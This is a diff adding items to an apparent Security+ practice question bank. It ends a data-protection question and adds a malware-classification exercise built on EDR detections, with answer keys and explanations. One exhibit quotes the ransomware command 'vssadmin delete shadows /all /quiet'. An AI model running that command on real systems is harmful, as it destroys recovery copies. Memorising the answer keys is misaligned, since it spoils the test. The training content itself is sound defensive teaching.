+    "solution": [
+     "S1",
+     "S2",
+     "S3"
+    ],
+    "explanations": {
+     "S1": "These random reference tokens reduce card-number exposure because the downstream systems have no access to the vault or the redemption service, so stolen tokens alone reveal no card numbers and cannot be used to charge. (Cryptographic tokens also exist; their protection depends on the key.)",
+     "S2": "Salting makes each hash unique, so a precomputed table for the algorithm is useless.",
+     "S3": "Anyone who can read the bucket would get both the ciphertext and the key; keys belong in a separate key management service.",
+     "S4": "Hashing is one-way by design; a value that must be recovered needs tokenization or encryption.",
+     "S5": "TLS protects data only in transit; once stored, the clinic must protect it at rest.",
+     "S6": "Properly implemented masking is applied server-side before display; the hidden digits are not sent to the agent's screen."
+    }
+   }
+  ],
+  "debrief": "Pick the method from the requirement: tokenization when a value must be usable later but kept out of most systems, masking when people need only part of a value, salted hashing when you only need to verify, encryption at rest for stored data and in transit for data on the move, and DLP to stop sensitive content from leaving. Classification follows the company's own policy: regulated data sits at the top, business secrets next, then internal and public information.",
+  "content_review": {
+   "batch": "pbq-c1",
+   "status": "independent_agent_reviewed",
+   "independently_verified": false
+  }
+ },
+ {
+  "pbq_id": "PBQ-0015",
+  "competency": "malware_attack_analysis",
+  "title": "Classifying malware from EDR detections",
+  "objective_ids": [
+   "2.4",
+   "4.8",
+   "4.5"
+  ],
+  "concept_ids": [
+   "2.4-C01",
+   "2.4-C02",
+   "2.4-C03",
+   "2.4-C04",
+   "2.4-C06",
+   "2.4-C07",
+   "2.4-C08",
+   "2.4-C09",
+   "4.8-C04",
+   "4.5-C27"
+  ],
+  "acronym_ids": [
+   "ACR-078",
+   "ACR-121",
+   "ACR-221"
+  ],
+  "difficulty": "medium",
+  "estimated_minutes": 7,
+  "source": "Original Security+ SY0-701 practice PBQ (Claude Code, 2026-11-08); not a CompTIA item",
+  "scenario": "The endpoint detection and response (EDR) console of a regional insurer shows seven detections from the past week on different hosts. As the analyst on duty you must identify the malware type behind each one and then choose the containment actions for the most urgent, the encryption running on file server FS-02.",
+  "constraints": [
+   "Each detection is independent of the others.",
+   "FS-02 is still powered on; the encryption is running under the service account svc_scan.",
+   "Backups are written nightly to a network-attached backup repository."
+  ],
+  "exhibits": [
+   {
+    "title": "EDR detections",
+    "type": "table",
+    "columns": [
+     "ID",
+     "Host",
+     "Observed behaviour"
+    ],
+    "rows": [
+     [
+      "I1",
+      "FS-02",
+      "Files on the finance share renamed to *.locked; README_RESTORE.txt in every folder; 'vssadmin delete shadows /all /quiet' executed"
+     ],
+     [
+      "I2",
+      "SRV-DB1",
+      "An unsigned kernel driver loaded at boot; a raw disk scan by the EDR finds files that the OS directory listing does not show, and a process missing from Task Manager"
+     ],
+     [
+      "I3",
+      "WS-212",
+      "A process installs a low-level keyboard hook and appends every keystroke to %APPDATA%\\kb.dat, which is uploaded hourly"
+     ],
+     [
+      "I4",
+      "SRV-HR",
+      "A scheduled script, created by former administrator d.kerr, checks daily whether the d.kerr account is disabled and if so deletes the payroll database"
+     ],
+     [
+      "I5",
+      "WS-031",
+      "A process scans TCP 445 across the subnet and copies itself to other hosts through an unpatched SMB flaw, with no user action"
+     ],
+     [
+      "I6",
+      "WS-118",
+      "A 'free PDF converter' the user downloaded works as advertised but also installed a hidden service that opens a remote shell to 203.0.113.80"
+     ],
+     [
+      "I7",
+      "WS-077",
+      "A browser extension records visited URLs, search terms and periodic screenshots and sends them to a tracking server"
+     ]
+    ]
+   }
+  ],
+  "tasks": [
+   {
+    "task_id": "T1",
+    "kind": "match",
+    "points": 5,
+    "prompt": "Match each detection to the malware type it best indicates.",
+    "items": [
+     {
+      "id": "I1",
+      "label": "I1 (FS-02): Files on the finance share renamed to *.locked; README_RESTORE.txt in every folder; 'vssadmin delete shadows /all /quiet' executed"
+     },
+     {
+      "id": "I2",
+      "label": "I2 (SRV-DB1): An unsigned kernel driver loaded at boot; a raw disk scan by the EDR finds files that the OS directory listing does not show, and a process missing from Task Manager"
+     },
+     {
+      "id": "I3",
+      "label": "I3 (WS-212): A process installs a low-level keyboard hook and appends every keystroke to %APPDATA%\\kb.dat, which is uploaded hourly"
+     },
+     {
+      "id": "I4",
+      "label": "I4 (SRV-HR): A scheduled script, created by former administrator d.kerr, checks daily whether the d.kerr account is disabled and if so deletes the payroll database"
+     },
+     {
+      "id": "I5",
+      "label": "I5 (WS-031): A process scans TCP 445 across the subnet and copies itself to other hosts through an unpatched SMB flaw, with no user action"
+     },
+     {
+      "id": "I6",
+      "label": "I6 (WS-118): A 'free PDF converter' the user downloaded works as advertised but also installed a hidden service that opens a remote shell to 203.0.113.80"
+     },
+     {
+      "id": "I7",
+      "label": "I7 (WS-077): A browser extension records visited URLs, search terms and periodic screenshots and sends them to a tracking server"
+     }
+    ],
+    "choices": [
+     {
+      "id": "ransomware",
+      "label": "Ransomware"
+     },
+     {
+      "id": "rootkit",
+      "label": "Rootkit"
+     },
+     {
+      "id": "keylogger",
+      "label": "Keylogger"
+     },
+     {
+      "id": "logic",
+      "label": "Logic bomb"
+     },
+     {
+      "id": "worm",
+      "label": "Worm"
+     },
+     {
+      "id": "trojan",
+      "label": "Trojan"
+     },
+     {
+      "id": "spyware",
+      "label": "Spyware"
+     },
+     {
+      "id": "virus",
+      "label": "Virus"
+     }
+    ],
+    "solution": {
+     "I1": "ransomware",
+     "I2": "rootkit",
+     "I3": "keylogger",
+     "I4": "logic",
+     "I5": "worm",
+     "I6": "trojan",
+     "I7": "spyware"
+    },
+    "explanations": {
+     "I1": "Encrypted, renamed files, a ransom note and deleted volume shadow copies (to block recovery) are ransomware.",
+     "I2": "A kernel-level component that hides files and processes from the OS, visible only to a lower-level scan, is a rootkit.",
+     "I3": "Capturing keystrokes and exfiltrating them is a keylogger.",
+     "I4": "Malicious code that waits for a trigger condition (the creator's account being disabled) is a logic bomb.",
+     "I5": "Self-propagation across the network through a vulnerability without user action is a worm. A virus replicates by infecting host code or files and executes when that host code runs; this exhibit instead shows autonomous network propagation.",
+     "I6": "Legitimate-looking software that secretly delivers a hidden remote-access function is a trojan (here a remote access trojan).",
+     "I7": "Covertly monitoring browsing activity and sending it to a third party is spyware."
+    }
+   },
+   {
+    "task_id": "T2",
+    "kind": "multi_select",
+    "points": 3,
+    "prompt": "Select EVERY appropriate immediate containment action for the encryption on FS-02 (I1).",
+    "choices": [
+     {
+      "id": "K1",
+      "label": "Isolate FS-02 from the network through the EDR agent while leaving it powered on"
+     },
+     {
+      "id": "K2",
+      "label": "Disable svc_scan, revoke its active sessions, and use EDR to stop the malicious encryption process while preserving relevant evidence as feasible"
+     },
+     {
+      "id": "K3",
+      "label": "Disconnect the network backup repository so the encryption cannot reach the backups"
+     },
+     {
+      "id": "K4",
+      "label": "Block the attacker's command-and-control addresses found by the EDR at the firewall"
+     },
+     {
+      "id": "K5",
+      "label": "Restore last night's backup onto FS-02 straight away so users can work"
+     },
+     {
+      "id": "K6",
+      "label": "Reimage FS-02 immediately, before any evidence is collected"
+     },
+     {
+      "id": "K7",
+      "label": "Pay the ransom so the attacker supplies a decryptor"
+     },
+     {
+      "id": "K8",
+      "label": "Uninstall the EDR agent on FS-02 to free resources for recovery"
+     }
+    ],
+    "solution": [
+     "K1",
+     "K2",
+     "K3",
+     "K4"
+    ],
+    "explanations": {
+     "K1": "Network isolation stops the spread to other shares while keeping memory evidence available.",
+     "K2": "Disabling svc_scan blocks new authentication with it, but it does not by itself end processes already running under its token. Revoking its sessions and stopping the encryption process with EDR (capturing evidence such as a memory image where feasible) is what stops the encryption.",
+     "K3": "Protecting the backups keeps the recovery option intact.",
+     "K4": "Blocking command-and-control cuts off the attacker's remote control.",
+     "K5": "Restoring before the infection is removed lets the malware encrypt the restored data again; that is recovery, after eradication.",
+     "K6": "Reimaging is eradication and recovery; doing it first destroys evidence needed to scope the incident.",
+     "K7": "Paying is not containment, does not guarantee decryption and may be illegal or against policy.",
+     "K8": "Removing the EDR agent removes the tool used to isolate and investigate the host."
+    }
+   }
+  ],
+  "debrief": "Classify malware by behaviour: encryption plus a ransom note is ransomware, hiding from the OS is a rootkit, keystroke capture is a keylogger, a trigger condition is a logic bomb, self-propagation without user action is a worm, a disguised program with a hidden function is a trojan, and covert activity monitoring is spyware. Contain first (isolate, disable the abused account, protect backups, block command and control) and leave eradication and recovery until the scope is known.",
+  "content_review": {
+   "batch": "pbq-c1",
+   "status": "independent_agent_reviewed",
+   "independently_verified": false
+  }
+ }
+]
